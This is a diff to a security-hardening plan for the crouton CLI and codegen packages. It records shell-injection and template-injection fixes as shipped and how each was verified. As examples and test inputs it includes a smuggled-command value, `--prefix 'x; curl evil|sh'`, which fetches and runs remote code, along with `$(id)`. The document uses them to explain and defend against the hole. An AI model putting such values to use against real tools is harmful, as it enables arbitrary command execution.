@@ -2,7 +2,7 @@
 
 |                  |                                                                                |
 | ---------------- | ------------------------------------------------------------------------------ |
-| **Status**       | 🔄 Phases 1–2 merged (#710, #712); Phases 3–6 in review (#713–#716)         |
+| **Status**       | 🔄 Phases 1, 2, 4 merged (#710, #712, #714); Phases 3, 5, 6 in review (#713, #715, #716) |
 | **Scope**        | The published `@ghentcdh/crouton-*` packages + the apps/templates they generate |
 | **Last updated** | 2026-11-30                                                                     |
 | **Related**      | `~/.opencode/plan/plan-security-hardening.md` (smartparrot deployment — consumer side) |
@@ -296,13 +296,13 @@ slots.
 | 3.3 | `fix(crouton-ui-vue)!: render Markdown toolbar labels as text` | `ToolbarAction.label` rendered as text; new optional `class` (defaults: `B` + `font-bold`, `I` + `italic`). | Replaced `v-html` instead of sanitising. **Breaking** for custom actions with HTML labels. |
 | 3.4 | `fix(crouton-vue): neutralise formulas in CSV export` | Cells starting with `=`, `+`, `-`, `@`, tab or CR get a `'` prefix; plain numbers (`-12`, `-1.234,5`) untouched. | — |
 
-**Verified:** `crouton-core:build` (schema drift = description only) + `lint,typecheck,test` for crouton-core, crouton-vue, crouton-ui-vue, crouton-forms-vue.
+**Verified:** e2e `authors/controls/markdown.spec.ts` › toolbar test (B/I visible as text, bold toggles) passes locally; `crouton-core:build` (schema drift = description only) + `lint,typecheck,test` for crouton-core, crouton-vue, crouton-ui-vue, crouton-forms-vue.
 
 ---
 
-## Phase 4 — CLI / codegen injection — ⏳ pending
+## Phase 4 — CLI / codegen injection — ✅ done (PR #714, merged)
 
-### 4.1 Shell injection in `create-crouton` — ⏳ pending
+### 4.1 Shell injection in `create-crouton` — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:563` interpolates `prefix` (from `--prefix`) into an
 `execSync` shell string; `cleanPath` (`runner.ts:59-67`) blocks `..`/absolute paths but not shell
@@ -312,24 +312,37 @@ metacharacters → `--prefix 'x; curl evil|sh'` runs arbitrary commands.
 Same treatment for `packages/crouton-codegen/src/prisma-shell.ts:62` (drop `shell: true` on Windows
 by resolving `.cmd` explicitly).
 
-### 4.2 Validate the project name — ⏳ pending
+### 4.2 Validate the project name — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:253-261` never validates `name`, unlike
 `add-project.ts:50,143-156` (`NAME_RE = /^[a-z][a-z0-9-]*$/`). A name with `../` escapes the target
 dir, and template rendering (`lib/render.ts:4-8`) is non-escaping, so `"`/newlines inject into
 generated `package.json`/`nx.json`/compose/Dockerfiles. Apply `NAME_RE` and escape template values.
 
-### 4.3 `create datasource` flags bypass validation — ⏳ pending
+### 4.3 `create datasource` flags bypass validation — ✅ done (PR #714)
 
 `packages/crouton-cli/src/create-datasource/runner.ts:66-89` validates `--name` only in the
 interactive prompt; the flag path is unvalidated and flows into paths and generated TypeScript
 (`datasource-scaffold.ts:98,128`). `--url-env` is interpolated unescaped into generated code
 (`datasource-scaffold.ts:181,224`). Validate both with the same name regex / env-var regex.
 
-### 4.4 `serializeSchemaTs` interpolation — ⏳ pending
+### 4.4 `serializeSchemaTs` interpolation — ✅ done (PR #714)
 
 `packages/crouton-codegen/src/serialize.ts:13-17` interpolates `exportName`/`importPath` into
 generated TS unescaped. Config-controlled today, but escape/validate before it becomes reachable.
+
+---
+
+### Phase 4 — what shipped (PR #714, branch `claude/fix/security-phase4-cli`)
+
+| Item | Commit | What changed | Deviation from the proposal above |
+| ---- | ------ | ------------ | --------------------------------- |
+| 4.1 | `fix(create-crouton): reject shell metacharacters in layout paths and names` + `fix(crouton-codegen): quote spawn args when Windows needs a shell` | `cleanPath` (all layout flags incl. `--prefix`) only allows `[A-Za-z0-9._/-]`. `runProcess` quotes args for cmd.exe when `shell: true` (Windows). | **Validate at the boundary instead of `execFileSync`**: `pnpm`/`npx` are `.cmd` shims on Windows and Node refuses to spawn `.cmd` without a shell (CVE-2024-27980), so `shell: true` cannot be dropped there. `%VAR%` expansion is not neutralised (`ponytail:` note) — args are developer paths. |
+| 4.2 | (same create-crouton commit) | `runCreate` rejects names not matching `PROJECT_NAME_RE = /^[a-z0-9][a-z0-9._-]*$/` (npm-style). | No escaping added to `render()`: every interpolated user value (name, layout paths) is now charset-restricted, so nothing can break out. |
+| 4.3 | `fix(crouton-cli): validate create datasource --name and --url-env flags` | `--name` checked with the prompt's regex; `--url-env` must be an env var name (`/^[A-Za-z_][A-Za-z0-9_]*$/`). | — |
+| 4.4 | `fix(crouton-codegen): refuse unsafe values in serializeSchemaTs` | `exportName` must be a JS identifier; `importPath` may not contain `'`, `\`, CR/LF → throws. | Reject instead of escape (keeps single-quote output byte-identical for existing files). |
+
+**Verified:** `lint,typecheck,test` for create-crouton (no test target), crouton-cli, crouton-codegen, crouton-api; regex sanity check (`x; curl evil\|sh`, `$(id)`, backticks, spaces rejected). **Not run:** `node tools/scaffold-smoke.mjs`.
 
 ---
 
